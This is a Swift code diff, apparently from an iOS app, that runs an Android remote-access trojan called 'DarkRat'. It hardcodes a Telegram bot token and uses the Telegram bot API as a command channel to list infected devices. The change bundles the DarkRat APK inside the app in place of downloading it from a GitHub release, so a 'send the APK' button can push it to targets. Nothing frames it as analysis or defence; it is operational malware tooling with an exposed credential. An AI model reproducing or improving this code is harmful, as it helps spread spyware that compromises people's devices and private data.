@@ -75,7 +75,6 @@ struct TelegramFile: Codable { let file_path: String? }
 enum CihazlarAPI {
     static let token = "9021287879:AAHMAzQZQ0wxS9GUGRAxwXkctngsI7Dq28c"
     static let api = "https://api.telegram.org/bot\(token)/"
-    static let apkURL = "https://github.com/leswes2/deneme/releases/download/apk-latest/DarkRat.apk"
 
     static func listele() async throws -> [Cihaz] {
         guard let url = URL(string: api + "getUpdates") else { throw URLError(.badURL) }
@@ -105,11 +104,14 @@ enum CihazlarAPI {
         return cihazlar
     }
 
+    // APK'yi artik internetten indirmiyor, IPA'nin icinden aliyor
     static func apkIndir() async throws -> URL {
-        let (tmp, _) = try await URLSession.shared.download(from: URL(string: apkURL)!)
+        guard let bundleURL = Bundle.main.url(forResource: "DarkRat", withExtension: "apk") else {
+            throw URLError(.fileDoesNotExist)
+        }
         let dst = FileManager.default.temporaryDirectory.appendingPathComponent("DarkRat.apk")
         try? FileManager.default.removeItem(at: dst)
-        try FileManager.default.moveItem(at: tmp, to: dst)
+        try FileManager.default.copyItem(at: bundleURL, to: dst)
         return dst
     }
 }
@@ -131,7 +133,7 @@ struct ATRATView: View {
                     Button { Task { await apkIndir() } } label: {
                         HStack {
                             Image(systemName: "square.and.arrow.up")
-                            Text(apkYukleniyor ? "İndiriliyor..." : "APK'yı Gönder")
+                            Text(apkYukleniyor ? "Hazırlanıyor..." : "APK'yı Gönder")
                                 .font(.subheadline.weight(.semibold))
                         }
                         .frame(maxWidth: .infinity)
